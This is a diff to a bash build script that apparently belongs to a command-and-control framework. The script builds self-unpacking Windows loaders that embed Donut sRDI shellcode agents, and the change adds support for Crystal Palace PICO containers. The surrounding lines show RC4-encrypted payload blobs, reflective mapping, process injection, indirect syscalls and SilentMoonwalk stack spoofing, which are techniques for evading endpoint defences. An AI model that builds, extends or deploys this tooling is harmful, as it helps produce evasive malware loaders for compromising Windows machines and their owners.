@@ -1,5 +1,6 @@
 #!/usr/bin/env bash
-# Build a self-unpacking Windows loader from a Donut sRDI shellcode blob.
+# Build a self-unpacking Windows loader from a Donut sRDI shellcode blob or
+# Crystal Palace PICO container.
 #
 # Runs on the C2 as a local module ("loader_windows"). Requires:
 #   * a MinGW-w64 cross compiler matching --arch
@@ -92,7 +93,7 @@ print_usage() {
 usage: build.sh --shellcode <agent.bin> [options]
 
 options:
-  --shellcode <path>   Donut sRDI shellcode .bin to embed (required)
+  --shellcode <path>   Donut sRDI shellcode or Crystal Palace PICO .bin to embed (PICO requires x64)
   --output <path>      output file (default: <shellcode dir>/<name>_svc.exe
                        for service, <name>_loader.exe for exe,
                        <name>_loader.dll for dll)
@@ -451,6 +452,8 @@ cp "$SCRIPT_DIR"/loader.c "$SCRIPT_DIR"/selfload.c "$SCRIPT_DIR"/stager.c "$SCRI
 	"$SCRIPT_DIR"/../common/ntsys.c "$SCRIPT_DIR"/../common/ntsys.h \
 	"$SCRIPT_DIR"/../../c_agent/src/pe_identity/pe_identity.c \
 	"$SCRIPT_DIR"/../../c_agent/src/pe_identity/pe_identity.h \
+	"$SCRIPT_DIR"/../Crystal-Kit/wrapper/pico_container.c \
+	"$SCRIPT_DIR"/../Crystal-Kit/wrapper/pico_container.h \
 	"$BUILDDIR"/
 cp "$C2_WIN"/api.c "$C2_WIN"/api.h "$C2_WIN"/api_hash.h \
 	"$C2_WIN"/api_registry.h "$C2_WIN"/ndll.c "$C2_WIN"/ndll.h \
@@ -561,6 +564,13 @@ if [[ "$EMBED_PAYLOAD" == 0 ]]; then
 	fi
 fi
 
+# ---- PICO container support (shared with Crystal-Kit's loader; x64 only) ----
+PICO_OBJ=""
+if [[ "$ARCH" == x64 || "$ARCH" == amd64 ]]; then
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -I. -c pico_container.c -o pico_container.o
+	PICO_OBJ="pico_container.o"
+fi
+
 # ---- in-process loader: one PE, one encrypted blob, no stage ----
 # Selected with --inject self --format exe (console main) or dll (exported
 # Run). It omits the stage DLL, reflective mapping, injection of another
@@ -612,7 +622,7 @@ EOF
 		-I. -c selfload.c -o selfload.o
 	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4.o
 	"${CC_CMD[@]}" $RELEASE_CFLAGS $C2_CFLAGS -c overlay_read.c -o overlay_read.o
-	SELF_OBJS="selfload.o rc4.o stage_data.o overlay_read.o"
+	SELF_OBJS="selfload.o rc4.o stage_data.o overlay_read.o $PICO_OBJ"
 	if [[ "$ARCH" == x64 || "$ARCH" == amd64 ]]; then
 		# The in-process container issues the same indirect syscalls as the
 		# injected one, so it carries the same ntsys layer and, when smw is
@@ -663,7 +673,7 @@ INJECT_FLAG=""
 	-I. -c loader.c -o loader_stage.o
 "${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra $SMW_FLAG -I. -c ntsys.c -o ntsys.o
 "${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4.o
-STAGE_OBJS="loader_stage.o rc4.o ntsys.o"
+STAGE_OBJS="loader_stage.o rc4.o ntsys.o $PICO_OBJ"
 if [[ -n "$SMW_FLAG" ]]; then
 	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -DSMW_USE_NDLL -I. -c smw/SilentMoonwalk.c -o smw/SilentMoonwalk.o
 	nasm -f "$NASM_FORMAT" smw/DesyncSpoofer.asm -o smw/DesyncSpoofer.o
